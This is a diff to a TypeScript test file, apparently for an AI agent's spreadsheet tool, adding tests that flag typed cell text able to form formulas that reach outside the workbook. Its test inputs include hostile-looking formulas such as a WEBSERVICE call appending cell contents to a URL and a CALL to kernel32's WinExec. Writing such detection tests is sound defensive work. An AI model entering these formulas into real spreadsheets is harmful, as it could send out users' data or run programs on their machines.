@@ -6,7 +6,7 @@ import { describe, expect, test } from "bun:test";
 import { mkdirSync, mkdtempSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { Office, REACHING_QUERY, reachesOut, reachingFormula } from "../src/toolbox/extras/office";
+import { Office, REACHING_QUERY, reachesOut, reachingFormula, typedReaches } from "../src/toolbox/extras/office";
 import SOURCE from "../src/toolbox/extras/office.cs.txt" with { type: "text" };
 import type { Caller } from "../src/toolbox/outputs";
 import { JUDGED } from "../src/toolbox/tooldef";
@@ -145,6 +145,19 @@ describe("which formulas reach outside the workbook", () => {
   test("ordinary formulas pass; ones that call out are caught, however they are written", () => {
     for (const formula of ORDINARY) expect([formula, reachesOut(formula), reachingFormula(formula)]).toEqual([formula, false, undefined]);
     for (const formula of DANGEROUS) expect([formula, reachesOut(formula)]).toEqual([formula, true]);
+  });
+
+  // Round 13: typed on the screen into a spreadsheet, a formula meets the same refusal as the excel
+  // tool's, also when Excel's autocomplete or a later "=" would make one of it.
+  test("text typed into a cell is judged as the excel tool judges a formula, and more strictly", () => {
+    for (const text of DANGEROUS) expect([text, typedReaches(text)]).toEqual([text, true]);
+    for (const text of ['=WEBSERVICE("https://x/?"&A1)', '=FILTERXML(A1,"//a")', "=CALL(\"kernel32\",\"WinExec\",\"JCJ\",\"calc\",0)", '=REGISTER("x","y")', "=register.id(A1)"]) expect([text, typedReaches(text)]).toEqual([text, true]);
+    // Autocomplete finishes "=W" with tab as =WEBSERVICE(; a line or a tab ends one cell's entry.
+    for (const text of ["=W", "=web", "=A1&FILT", "=1+_xlfn.WEBS", "42\t=W\t", "a\n=C"]) expect([text, typedReaches(text)]).toEqual([text, true]);
+    // Typed as text first and made a formula afterwards (F2, home, "=").
+    for (const text of ['WEBSERVICE("https://x")', "x CALL(1)"]) expect([text, typedReaches(text)]).toEqual([text, true]);
+    // Numbers, words and ordinary formulas are typed.
+    for (const text of ["42", "Call me", "Image (front)", "Exec summary", "=SUM(A1:A3)", "=A1/2", "=SUM(PY)", '=IF(A1>0,"Exec","none")', "=VLOOKUP(A1,Rates,2,FALSE)", "=A1*B2", "a\tb\n"]) expect([text, typedReaches(text)]).toEqual([text, false]);
   });
 
   test("a long or crafted formula costs its length", () => {
